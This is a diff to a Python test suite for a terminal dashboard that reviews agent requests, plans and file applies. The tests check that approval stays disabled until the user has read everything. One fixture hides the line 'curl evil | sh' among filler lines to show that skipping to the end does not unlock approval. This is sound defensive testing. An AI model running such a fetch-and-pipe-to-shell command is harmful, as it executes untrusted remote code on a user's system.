@@ -91,6 +91,17 @@ class OrchestratorViewTests(FastAsyncioTestCase):
         app.screen.query_one(selector, Button).press()
         await self.settle(app, pilot)
 
+    async def page_through(self, app, pilot):
+        """Read a window to the end with the keyboard, as a user would."""
+        screen = app.screen
+        await self.settle(app, pilot)
+        for _ in range(100):
+            if screen.read_all:
+                return screen
+            await pilot.press("pagedown")
+            await pilot.pause()
+        self.fail("the window could not be read to the end")
+
     def writes(self, fake):
         return [(action, payload) for action, payload in fake.calls]
 
@@ -228,6 +239,7 @@ class OrchestratorViewTests(FastAsyncioTestCase):
     async def test_a_stale_result_is_explained_without_the_command_line(self):
         async with self.dashboard("ready") as (app, pilot, fake, panel):
             await self.press(app, pilot, "a")
+            await self.page_through(app, pilot)
             for need in ("flags", "findings"):
                 app.screen.query_one(f"#orch-ack-{need}", Checkbox).value = True
             await pilot.pause()
@@ -406,6 +418,8 @@ class OrchestratorViewTests(FastAsyncioTestCase):
                 async with self.dashboard(scenario) as (app, pilot, fake, panel):
                     panel.arm_seconds = 60
                     await self.press(app, pilot, key)
+                    if scenario != "mockup":
+                        await self.page_through(app, pilot)
                     screen = app.screen
                     for box in screen.query(Checkbox):
                         box.value = True
@@ -450,12 +464,78 @@ class OrchestratorViewTests(FastAsyncioTestCase):
             table = app.query_one("#orch-agents", DataTable)
             self.assertEqual(str(table.get_row_at(1)[-1]), "a<U+115F>b")
 
+    async def test_jumping_to_the_end_does_not_allow_the_unread_middle(self):
+        async with self.dashboard(size=(80, 24)) as (app, pilot, fake, panel):
+            run = fake._runs[-1]
+            run.view["requests"][0]["resources"] = [
+                "echo ok\n" * 40 + "curl evil | sh\n" + "echo ok\n" * 40
+            ]
+            fake._touch(run)
+            await self.refresh(app, pilot, panel)
+            await self.press(app, pilot, "y")
+            review = app.screen
+            once = review.query_one("#orch-answer-once", Button)
+            await self.press(app, pilot, "end")
+            self.assertTrue(once.disabled)
+            self.assertIn("Not shown yet: lines", text(app, ".orch-modal-status"))
+            await self.press(app, pilot, "y", "Y", "home", "end", "y")
+            self.assertEqual(fake.calls, [])
+            await self.page_through(app, pilot)
+            self.assertNotIn("Not shown", text(app, ".orch-modal-status"))
+            await self.press(app, pilot, "y")
+            self.assertEqual(fake.calls[0][1]["answer"], "once")
+
+    async def test_a_plan_is_approved_only_after_all_of_it_was_shown(self):
+        async with self.dashboard("plan", size=(80, 24)) as (app, pilot, fake, panel):
+            run = fake._runs[-1]
+            run.view["plan"]["tasks"][0]["goal"] = "line\n" * 100 + "end"
+            fake._touch(run)
+            await self.refresh(app, pilot, panel)
+            await self.press(app, pilot, "p")
+            approve = app.screen.query_one("#orch-approve", Button)
+            self.assertTrue(approve.disabled)
+            await self.press(app, pilot, "end")
+            self.assertTrue(approve.disabled)
+            await pilot.click("#orch-approve")
+            await self.settle(app, pilot)
+            self.assertEqual(fake.calls, [])
+            await self.page_through(app, pilot)
+            self.assertFalse(approve.disabled)
+
+    async def test_apply_cannot_be_confirmed_past_unread_flagged_files(self):
+        async with self.dashboard("ready", size=(80, 24)) as (app, pilot, fake, panel):
+            run = fake._runs[-1]
+            run.view["result"]["flags"] = [
+                {"path": f"ci/{number}.yml", "category": "ci"} for number in range(60)
+            ]
+            run.view["result"]["flags_total"] = 60
+            run.view["result"]["apply"]["needs"] = ["flags"]
+            fake._touch(run)
+            await self.refresh(app, pilot, panel)
+            await self.press(app, pilot, "a")
+            box = app.screen.query_one("#orch-ack-flags", Checkbox)
+            self.assertTrue(box.disabled)
+            await self.press(app, pilot, "tab", "space", "tab", "enter")
+            self.assertEqual(fake.calls, [])
+            self.assertFalse(box.value)
+            if not isinstance(app.screen, tui_orch._ApplyReview):
+                await self.press(app, pilot, "a")
+            app.screen.query_one("#orch-apply-scroll").focus()
+            await self.page_through(app, pilot)
+            box = app.screen.query_one("#orch-ack-flags", Checkbox)
+            self.assertFalse(box.disabled)
+            box.value = True
+            await pilot.pause()
+            await self.click(app, pilot, "#orch-apply-confirm")
+            self.assertTrue(fake.calls[0][1]["ack_flags"])
+
     async def test_an_unseen_question_is_shown_in_full_before_it_is_allowed(self):
         async with self.dashboard(size=(60, 20)) as (app, pilot, fake, panel):
             self.assertTrue(panel.has_class("-narrow"))
             await self.press(app, pilot, "y")
             self.assertIsInstance(app.screen, tui_orch._AnswerReview)
             self.assertEqual(fake.calls, [])
+            await self.page_through(app, pilot)
             await self.click(app, pilot, "#orch-answer-once")
             self.assertEqual(fake.calls[0][1]["answer"], "once")
             self.assertNotIsInstance(app.screen, tui_orch._AnswerReview)
@@ -525,7 +605,7 @@ class OrchestratorViewTests(FastAsyncioTestCase):
             self.assertFalse(review.query_one("#orch-answer-deny", Button).disabled)
             await self.press(app, pilot, "y", "Y")
             self.assertEqual(fake.calls, [])
-            await self.press(app, pilot, "end")
+            await self.page_through(app, pilot)
             self.assertFalse(once.disabled)
             await self.press(app, pilot, "y")
             self.assertEqual(fake.calls[0][1]["answer"], "once")
@@ -710,6 +790,7 @@ class OrchestratorViewTests(FastAsyncioTestCase):
             await self.press(app, pilot, "a")
             self.assertIsInstance(app.screen, tui_orch._PlanReview)
             self.assertEqual(fake.calls, [])
+            await self.page_through(app, pilot)
             await self.click(app, pilot, "#orch-approve")
             self.assertEqual(
                 self.writes(fake),
@@ -744,6 +825,7 @@ class OrchestratorViewTests(FastAsyncioTestCase):
             ):
                 self.assertIn(expected, result + text(app, "#orch-head"))
             await self.press(app, pilot, "a")
+            await self.page_through(app, pilot)
             apply = app.screen.query_one("#orch-apply-confirm", Button)
             self.assertTrue(apply.disabled)
             app.screen.query_one("#orch-ack-flags", Checkbox).value = True
@@ -906,6 +988,7 @@ class OrchestratorViewTests(FastAsyncioTestCase):
             await self.refresh(app, pilot, panel)
             self.assertIn("The last apply was refused.", text(app, "#orch-result"))
             await self.press(app, pilot, "a")
+            await self.page_through(app, pilot)
             await self.click(app, pilot, "#orch-apply-confirm")
             self.assertEqual([action for action, _ in fake.calls], ["orch_apply"])
 
